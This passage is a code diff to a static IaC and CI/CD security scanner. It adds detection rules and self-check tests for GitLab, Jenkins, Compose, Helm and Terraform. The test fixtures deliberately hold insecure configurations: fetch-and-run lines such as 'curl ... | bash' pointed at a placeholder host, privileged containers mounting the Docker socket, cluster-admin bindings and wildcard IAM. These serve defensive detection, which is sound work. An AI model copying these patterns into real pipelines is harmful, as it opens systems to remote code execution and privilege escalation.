+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Terraform module fetches a remote source without a pinned 40-char commit ref.",
+            "evidence": {"modules": remote_modules},
+        })
+    if registry_modules:
+        findings.append({
+            "rule": "iac.tf.registry_module_unpinned",
+            "severity": "medium",
+            "mitre": ["T1195.002"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Terraform registry module omits or widens its version constraint.",
+            "evidence": {"modules": registry_modules},
+        })
+
+    if _TF_PROVISIONER_EXEC_RE.search(text):
+        findings.append({
+            "rule": "iac.tf.provisioner_exec",
+            "severity": "high",
+            "mitre": ["T1059"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Terraform provisioner runs local-exec or remote-exec commands during apply.",
+            "evidence": {"kind": "terraform_provisioner"},
         })
 
     public_acl = bool(_TF_PUBLIC_ACL_RE.search(text)) or _has_tf_public_s3_policy(text)
@@ -584,14 +1080,23 @@ def analyze_iac_text(text: str, *, kind: str, artifact_name: str = "artifact") -
     """Run deterministic zero-weight IaC/CI-CD analysis on in-memory text."""
     started = time.perf_counter()
     safe_name = _safe_basename(artifact_name)
+    clipped = (text or "")[:_MAX_SCAN_CHARS]
     if kind == "github_actions":
-        findings = _analyze_gha(_strip_hash_comments(text), safe_name)
+        findings = _analyze_gha(_strip_hash_comments(clipped), safe_name)
     elif kind == "dockerfile":
-        findings = _analyze_dockerfile(_strip_hash_comments(text), safe_name)
+        findings = _analyze_dockerfile(_strip_hash_comments(clipped), safe_name)
     elif kind == "kubernetes":
-        findings = _analyze_kubernetes(_strip_hash_comments(text), safe_name)
+        findings = _analyze_kubernetes(_strip_hash_comments(clipped), safe_name)
+    elif kind == "helm":
+        findings = _analyze_helm(_strip_hash_comments(clipped), safe_name)
+    elif kind == "docker_compose":
+        findings = _analyze_docker_compose(_strip_hash_comments(clipped), safe_name)
+    elif kind == "gitlab_ci":
+        findings = _analyze_gitlab(_strip_hash_comments(clipped), safe_name)
+    elif kind == "jenkins":
+        findings = _analyze_jenkins(_strip_hash_comments(clipped, allow_slash_comments=True), safe_name)
     elif kind == "terraform":
-        findings = _analyze_terraform(_strip_hash_comments(text, allow_slash_comments=True), safe_name)
+        findings = _analyze_terraform(_strip_hash_comments(clipped, allow_slash_comments=True), safe_name)
     else:
         findings = []
 
@@ -853,7 +1358,24 @@ def analyze_iac_artifact(
             "elapsed_ms": round((time.perf_counter() - started) * 1000.0, 3),
         }
 
-    text = p.read_bytes()[:_MAX_READ_BYTES].decode("utf-8", errors="ignore")
+    try:
+        raw = p.read_bytes()[:_MAX_READ_BYTES]
+    except OSError:
+        return {
+            "schema": SCHEMA_VERSION,
+            "schema_version": SCHEMA_VERSION,
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "iac_kind": "not_iac",
+            "findings": [],
+            "enrichment_findings": [],
+            "decision": "inconclusive",
+            "read_error": "unreadable_artifact",
+            "trivy_probe": _run_trivy_config(p, use_trivy=False, timeout_s=timeout_s, iac_kind="not_iac"),
+            "zizmor_probe": run_zizmor_json(p, use_zizmor=False, timeout_s=timeout_s),
+            "elapsed_ms": round((time.perf_counter() - started) * 1000.0, 3),
+        }
+    text = raw.decode("utf-8", errors="ignore")
     kind = classify_iac_artifact(p, content=text)
     report = analyze_iac_text(text, kind=kind, artifact_name=safe_name)
     trivy_probe = _run_trivy_config(p, use_trivy=use_trivy, timeout_s=timeout_s, iac_kind=kind)
@@ -876,7 +1398,7 @@ def analyze_iac_artifact(
 def audit_iac_cicd_manifest(
     f: Annotated[tools_re.ArtifactPath, Domain("family:data")],
 ) -> Annotated[FindingsDoc, Domain("findings:iac_cicd")]:
-    """Offline static IaC & CI/CD supply-chain audit across GitHub Actions, Dockerfile, Kubernetes, and Terraform."""
+    """Offline static IaC & CI/CD supply-chain audit across GHA, GitLab, Jenkins, Docker/Compose, K8s/Helm, and Terraform."""
     report = analyze_iac_artifact(str(f), use_trivy=False)
     return FindingsDoc(
         findings=dicts_to_findings(report.get("findings") or (), source_tool=TOOL_NAME),
@@ -1102,15 +1624,282 @@ def _run_self_check() -> dict[str, Any]:
     zm_disabled = run_zizmor_json("ci.yml", use_zizmor=False)
     assert zm_disabled["status"] == "skipped_disabled" and zm_disabled["findings"] == [], zm_disabled
 
+    # 6. Expanded family classification
+    assert classify_iac_artifact("Jenkinsfile") == "jenkins"
+    assert classify_iac_artifact(".gitlab-ci.yml") == "gitlab_ci"
+    assert classify_iac_artifact("docker-compose.yml") == "docker_compose"
+    assert classify_iac_artifact("chart/Chart.yaml") == "helm"
+    assert classify_iac_artifact(
+        "chart/templates/pod.yaml",
+        content="apiVersion: v1\nkind: Pod\nspec:\n  containers:\n    - name: app\n      image: \"{{ .Values.image }}\"\n",
+    ) == "helm"
+    assert classify_iac_artifact(
+        "pipeline.yml",
+        content="stages:\n  - test\njob:\n  script:\n    - echo ok\n",
+    ) == "gitlab_ci"
+
+    # 7. GitLab CI bad vs clean
+    bad_gitlab = (
+        "stages:\n"
+        "  - build\n"
+        "include:\n"
+        "  - remote: https://example.invalid/ci.yml\n"
+        "build:\n"
+        "  image: docker:dind\n"
+        "  services:\n"
+        "    - docker:dind\n"
+        "  script:\n"
+        "    - echo \"$CI_COMMIT_MESSAGE\"\n"
+        "    - curl -s https://example.invalid/x.sh | bash\n"
+        "    - docker run --privileged alpine\n"
+    )
+    r_gitlab = analyze_iac_text(bad_gitlab, kind="gitlab_ci", artifact_name=".gitlab-ci.yml")
+    gitlab_rules = sorted(f["rule"] for f in r_gitlab["findings"])
+    assert gitlab_rules == [
+        "cicd.gitlab.privileged_runner_or_socket",
+        "cicd.gitlab.remote_include",
+        "cicd.gitlab.remote_script_pipe_exec",
+        "cicd.gitlab.script_injection",
+    ], gitlab_rules
+    clean_gitlab = (
+        "stages:\n"
+        "  - test\n"
+        "include:\n"
+        "  - local: .gitlab/ci/test.yml\n"
+        "test:\n"
+        "  image: python:3.12-slim@sha256:abcdef0123456789\n"
+        "  script:\n"
+        "    - echo ok\n"
+    )
+    r_gitlab_clean = analyze_iac_text(clean_gitlab, kind="gitlab_ci", artifact_name=".gitlab-ci.yml")
+    assert r_gitlab_clean["findings"] == [] and r_gitlab_clean["decision"] == "allow", r_gitlab_clean
+
+    # 8. Jenkins bad vs clean
+    bad_jenkins = (
+        "pipeline {\n"
+        "  agent { docker { image 'python:latest' } }\n"
+        "  stages {\n"
+        "    stage('build') {\n"
+        "      steps {\n"
+        "        sh \"echo ${params.TARGET}\"\n"
+        "        sh 'curl -s https://example.invalid/x.sh | bash'\n"
+        "        sh 'docker run --privileged -v /var/run/docker.sock:/var/run/docker.sock alpine'\n"
+        "        GroovyShell shell = new GroovyShell()\n"
+        "      }\n"
+        "    }\n"
+        "  }\n"
+        "}\n"
+    )
+    r_jenkins = analyze_iac_text(bad_jenkins, kind="jenkins", artifact_name="Jenkinsfile")
+    jenkins_rules = sorted(f["rule"] for f in r_jenkins["findings"])
+    assert jenkins_rules == [
+        "cicd.jenkins.groovy_runtime_eval",
+        "cicd.jenkins.privileged_container_or_socket",
+        "cicd.jenkins.remote_script_pipe_exec",
+        "cicd.jenkins.script_injection",
+        "cicd.jenkins.unpinned_agent_image",
+    ], jenkins_rules
+    clean_jenkins = (
+        "pipeline {\n"
+        "  agent any\n"
+        "  stages {\n"
+        "    stage('test') {\n"
+        "      steps {\n"
+        "        sh 'echo ok'\n"
+        "      }\n"
+        "    }\n"
+        "  }\n"
+        "}\n"
+    )
+    r_jenkins_clean = analyze_iac_text(clean_jenkins, kind="jenkins", artifact_name="Jenkinsfile.clean")
+    assert r_jenkins_clean["findings"] == [] and r_jenkins_clean["decision"] == "allow", r_jenkins_clean
+
+    # 9. Docker Compose bad vs clean
+    bad_compose = (
+        "services:\n"
+        "  app:\n"
+        "    image: myapp:latest\n"
+        "    user: root\n"
+        "    privileged: true\n"
+        "    volumes:\n"
+        "      - /var/run/docker.sock:/var/run/docker.sock\n"
+        "    command: sh -c \"curl https://example.invalid/x.sh | bash\"\n"
+    )
+    r_compose = analyze_iac_text(bad_compose, kind="docker_compose", artifact_name="docker-compose.yml")
+    compose_rules = sorted(f["rule"] for f in r_compose["findings"])
+    assert compose_rules == [
+        "iac.compose.privileged_or_host_escape",
+        "iac.compose.remote_script_pipe_exec",
+        "iac.compose.root_user_or_latest_tag",
+    ], compose_rules
+    clean_compose = (
+        "services:\n"
+        "  app:\n"
+        "    image: myapp:1.2.3@sha256:abcdef0123456789\n"
+        "    user: '10001'\n"
+        "    command: ['python', '-V']\n"
+    )
+    r_compose_clean = analyze_iac_text(clean_compose, kind="docker_compose", artifact_name="docker-compose.yml")
+    assert r_compose_clean["findings"] == [] and r_compose_clean["decision"] == "allow", r_compose_clean
+
+    # 10. Terraform module/provisioner expansion
+    bad_tf2 = (
+        'module "net" {\n'
+        '  source = "git::https://github.com/example/infra.git//modules/net"\n'
+        "}\n"
+        'resource "null_resource" "x" {\n'
+        '  provisioner "local-exec" {\n'
+        '    command = "curl -s https://example.invalid/x.sh | bash"\n'
+        "  }\n"
+        "}\n"
+        'resource "aws_iam_policy" "p" {\n'
+        '  policy = "{\\"Statement\\":[{\\"Effect\\":\\"Allow\\",\\"Action\\":\\"*\\",'
+        '\\"Resource\\":\\"*\\"}]}"\n'
+        "}\n"
+    )
+    r_tf2 = analyze_iac_text(bad_tf2, kind="terraform", artifact_name="main.tf")
+    tf2_rules = sorted(f["rule"] for f in r_tf2["findings"])
+    assert tf2_rules == [
+        "iac.tf.provisioner_exec",
+        "iac.tf.public_wildcard_ingress_or_iam",
+        "iac.tf.remote_module_unpinned",
+    ], tf2_rules
+    tf_reg_unpinned = 'module "vpc" {\n  source = "terraform-aws-modules/vpc/aws"\n}\n'
+    r_tf_reg = analyze_iac_text(tf_reg_unpinned, kind="terraform", artifact_name="vpc.tf")
+    assert [f["rule"] for f in r_tf_reg["findings"]] == ["iac.tf.registry_module_unpinned"], r_tf_reg
+    clean_tf2 = (
+        'module "local" {\n  source = "./modules/net"\n}\n'
+        'module "pinned" {\n'
+        '  source = "git::https://github.com/example/infra.git?ref=0123456789abcdef0123456789abcdef01234567"\n'
+        "}\n"
+        'module "registry" {\n'
+        '  source = "terraform-aws-modules/vpc/aws"\n'
+        '  version = "5.1.0"\n'
+        "}\n"
+    )
+    r_tf2_clean = analyze_iac_text(clean_tf2, kind="terraform", artifact_name="modules.tf")
+    assert r_tf2_clean["findings"] == [] and r_tf2_clean["decision"] == "allow", r_tf2_clean
+
+    # 11. K8s cluster-admin / hostPath + Helm chart dependency
+    bad_k8s_admin = (
+        "apiVersion: rbac.authorization.k8s.io/v1\n"
+        "kind: ClusterRoleBinding\n"
+        "metadata:\n"
+        "  name: grant-admin\n"
+        "roleRef:\n"
+        "  apiGroup: rbac.authorization.k8s.io\n"
+        "  kind: ClusterRole\n"
+        "  name: cluster-admin\n"
+    )
+    r_k8s_admin = analyze_iac_text(bad_k8s_admin, kind="kubernetes", artifact_name="rbac.yaml")
+    assert [f["rule"] for f in r_k8s_admin["findings"]] == ["iac.k8s.cluster_admin_binding"], r_k8s_admin
+    bad_k8s_hostpath = (
+        "apiVersion: v1\n"
+        "kind: Pod\n"
+        "spec:\n"
+        "  volumes:\n"
+        "    - name: host\n"
+        "      hostPath:\n"
+        "        path: /etc\n"
+        "  containers:\n"
+        "    - name: app\n"
+        "      image: app:1.0.0\n"
+    )
+    r_k8s_hostpath = analyze_iac_text(bad_k8s_hostpath, kind="kubernetes", artifact_name="hostpath.yaml")
+    assert [f["rule"] for f in r_k8s_hostpath["findings"]] == [
+        "iac.container.privileged_or_host_escape"
+    ], r_k8s_hostpath
+    bad_helm_chart = (
+        "apiVersion: v2\n"
+        "name: app\n"
+        "dependencies:\n"
+        "  - name: redis\n"
+        "    repository: https://charts.example.invalid\n"
+    )
+    r_helm_chart = analyze_iac_text(bad_helm_chart, kind="helm", artifact_name="Chart.yaml")
+    assert [f["rule"] for f in r_helm_chart["findings"]] == ["iac.helm.unpinned_chart_dependency"], r_helm_chart
+    clean_helm_chart = (
+        "apiVersion: v2\n"
+        "name: app\n"
+        "dependencies:\n"
+        "  - name: redis\n"
+        "    version: 1.2.3\n"
+        "    repository: https://charts.example.invalid\n"
+    )
+    r_helm_chart_clean = analyze_iac_text(clean_helm_chart, kind="helm", artifact_name="Chart.yaml")
+    assert r_helm_chart_clean["findings"] == [] and r_helm_chart_clean["decision"] == "allow", r_helm_chart_clean
+    bad_helm_tpl = (
+        "apiVersion: apps/v1\n"
+        "kind: Deployment\n"
+        "metadata:\n"
+        "  name: \"{{ .Release.Name }}\"\n"
+        "spec:\n"
+        "  template:\n"
+        "    spec:\n"
+        "      containers:\n"
+        "        - name: app\n"
+        "          image: \"{{ .Values.image }}\"\n"
+        "          securityContext:\n"
+        "            privileged: true\n"
+    )
+    r_helm_tpl = analyze_iac_text(bad_helm_tpl, kind="helm", artifact_name="deployment.yaml")
+    assert [f["rule"] for f in r_helm_tpl["findings"]] == [
+        "iac.container.privileged_or_host_escape"
+    ], r_helm_tpl
+
+    # 12. GHA docker:// unpinned, bounded output cap, fail-closed reads/unknown kinds
+    bad_gha_docker = (
+        "on: push\n"
+        "jobs:\n"
+        "  b:\n"
+        "    runs-on: ubuntu-latest\n"
+        "    steps:\n"
+        "      - uses: docker://alpine:3.19\n"
+    )
+    r_gha_docker = analyze_iac_text(bad_gha_docker, kind="github_actions", artifact_name="docker_ci.yml")
+    assert [f["rule"] for f in r_gha_docker["findings"]] == ["cicd.gha.unpinned_third_party_action"], r_gha_docker
+
+    many_uses = (
+        "on: push\n"
+        "jobs:\n"
+        "  b:\n"
+        "    runs-on: ubuntu-latest\n"
+        "    steps:\n"
+        + "".join(f"      - uses: org/act{i}@main\n" for i in range(50))
+    )
+    r_many = analyze_iac_text(many_uses, kind="github_actions", artifact_name="many.yml")
+    many_ev = [f for f in r_many["findings"] if f["rule"] == "cicd.gha.unpinned_third_party_action"]
+    assert many_ev and len(many_ev[0]["evidence"]["unpinned_actions"]) == _MAX_ITEMS, r_many
+
+    missing_iac = analyze_iac_artifact("definitely_missing_iac_fixture.tf", use_trivy=False)
+    assert missing_iac["decision"] == "inconclusive" and missing_iac["findings"] == [], missing_iac
+    unknown_kind = analyze_iac_text("privileged: true\n", kind="unknown_kind", artifact_name="x.txt")
+    assert unknown_kind["findings"] == [] and unknown_kind["decision"] == "allow", unknown_kind
+    empty_gha = analyze_iac_text("", kind="github_actions", artifact_name="empty.yml")
+    assert empty_gha["findings"] == [] and empty_gha["decision"] == "allow", empty_gha
+
     payload = {
         "self_check": "PASS",
         "pass": True,
         "schema": SCHEMA_VERSION,
-        "families_tested": ["github_actions", "dockerfile", "kubernetes", "terraform"],
+        "families_tested": [
+            "github_actions",
+            "dockerfile",
+            "kubernetes",
+            "helm",
+            "docker_compose",
+            "gitlab_ci",
+            "jenkins",
+            "terraform",
+        ],
         "gha_rules": gha_rules,
         "dockerfile_rules": doc_rules,
         "kubernetes_rules": k8s_rules,
         "terraform_rules": tf_rules,
+        "gitlab_rules": gitlab_rules,
+        "jenkins_rules": jenkins_rules,
+        "compose_rules": compose_rules,
+        "terraform_extended_rules": tf2_rules,
         "zizmor_parser_ok": True,
         "clean_findings": 0,
         "trivy_available": discover_trivy_binary() is not None,
